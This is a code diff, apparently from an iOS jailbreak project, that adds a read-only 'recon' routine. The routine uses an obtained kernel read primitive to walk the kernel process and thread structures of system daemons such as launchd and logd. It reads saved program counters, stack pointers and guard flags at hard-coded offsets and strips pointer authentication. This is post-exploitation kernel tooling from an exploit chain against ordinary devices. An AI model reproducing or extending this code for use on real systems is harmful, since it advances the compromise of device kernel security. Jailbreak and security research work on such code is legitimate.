+// ---------------------------------------------------------------------------
+static void rc_recon_task(const char *label, uint64_t proc)
+{
+    uint32_t pid = rc32_safe(proc + 0x60);
+    uint64_t task = proc_task(proc);
+    uint64_t threads[32];
+    int nt = rc_task_threads2(task, threads, 32);
+    uint64_t guard = (uint32_t)(rc64_safe(task + RC_TASK_EXC_GUARD - 4) >> 32);
+    NSLog(@"[rc] recon: %-14s proc=%#llx pid=%u task=%#llx threads=%d exc_guard=%#llx",
+          label, proc, pid, task, nt, guard);
+    int onCpu = 0;
+    for (int i = 0; i < nt; i++) {
+        uint64_t t = threads[i];
+        uint64_t tro = rc_tro_of(t);
+        uint32_t ctid = rc32_safe(t + RC_THREAD_CTID);
+        uint64_t cpuRaw = rc64_safe(t + RC_CPU_DATA_P);
+        uint64_t cpuPtr = rc_kptr_ok(cpuRaw) ? cpuRaw : rc_unpac_ptr(cpuRaw);
+        uint64_t active = rc_kptr_ok(cpuPtr) ? rc64_safe(cpuPtr + RC_CPU_ACTIVE_THREAD) : 0;
+        BOOL oncpu = (active == t);
+        unsigned cpuOff = RC_CPU_DATA_P;
+        // rc26: dropped the 6-offset cpu_data fallback probe.  It cost up to
+        // 12 windows per thread (~500 over a recon) and every candidate has
+        // reported oncpu_threads=0 under the primary RC_CPU_DATA_P check.
+        if (oncpu) onCpu++;
+        uint32_t ast = rc32_safe(t + RC_THREAD_AST);
+        uint32_t mflags = rc32_safe(t + RC_THREAD_MACHINE_FLAGS);
+        uint32_t opt = rc32_safe(t + RC_THREAD_OPTIONS);
+        uint64_t savedRaw = rc64_safe(t + RC_THREAD_SAVED_STATE);
+        uint64_t saved = rc_unpac_ptr(savedRaw);
+        uint64_t spc = rc_kptr_ok(saved) ? rc64_safe(saved + RC_STATE_PC) : 0;
+        uint64_t ssp = rc_kptr_ok(saved) ? rc64_safe(saved + RC_STATE_SP) : 0;
+        NSLog(@"[rc] recon:   th[%2d] ptr=%#llx tro=%#llx ctid=%u oncpu=%d@%#x "
+              "ast=%#x mflags=%#x opt=%#x saved=%#llx spc=%#llx ssp=%#llx",
+              i, t, tro, ctid, oncpu, cpuOff, ast, mflags, opt, saved, spc, ssp);
+    }
+    NSLog(@"[rc] recon: %-14s oncpu_threads=%d", label, onCpu);
+}
+
+int frankiesl0p_rc_recon(void)
+{
+    NSLog(@"[rc] recon start (read-only)");
+    jbinfo_initialize_boot_constants();
+    libjailbreak_translation_init();
+    rc_krw_read_failed_reset();
+    int found = 0;
+    const size_t candidateCount = 11;
+
+    static const char *cands[] = {"logd", "syslogd", "configd", "powerd",
+                                  "notifyd", "lockdownd", "fseventsd",
+                                  "runningboardd", "backboardd", "launchd",
+                                  "watchdogd"};
+    uint64_t procs[sizeof(cands) / sizeof(cands[0])] = {0};
+#if defined(RC_TARGET_24B119)
+    rc_proc_scan(cands, (int)(sizeof(cands) / sizeof(cands[0])), procs);
+    if (rc_krw_read_failed()) {
+        NSLog(@"[rc] recon: ABORT in proc scan — KRW read failed");
+        return -1;
+    }
+#else
+    for (size_t c = 0; c < sizeof(cands) / sizeof(cands[0]); c++)
+        procs[c] = rc_proc_by_name(cands[c]);
+#endif
+    for (size_t c = 0; c < sizeof(cands) / sizeof(cands[0]); c++) {
+        uint64_t proc = procs[c];
+        if (rc_krw_read_failed()) {
+            NSLog(@"[rc] recon: ABORT after %d/%zu candidates — KRW read failed",
+                  found, candidateCount);
+            return -1;
+        }
+        if (!proc || !rc32_safe(proc + 0x60)) {
+            NSLog(@"[rc] recon: %-14s not found", cands[c]);
+            continue;
+        }
+        rc_recon_task(cands[c], proc);
+        if (rc_krw_read_failed()) {
+            NSLog(@"[rc] recon: ABORT during %s — KRW read failed", cands[c]);
+            return -1;
+        }
+        ++found;
+    }
+    uint64_t self = proc_self();
+    if (rc_krw_read_failed()) {
+        NSLog(@"[rc] recon: ABORT in proc_self — KRW read failed");
+        return -1;
+    }
+    if (self) rc_recon_task("@self", self);
+    if (rc_krw_read_failed()) {
+        NSLog(@"[rc] recon: ABORT during @self — KRW read failed");
+        return -1;
+    }
+    NSLog(@"[rc] recon done (no writes performed) found=%d", found);
+    return found > 0 ? 0 : -1;
+}
+
 int frankiesl0p_rc_signargtest(void)
 {
     NSLog(@"[rc] signargtest start");
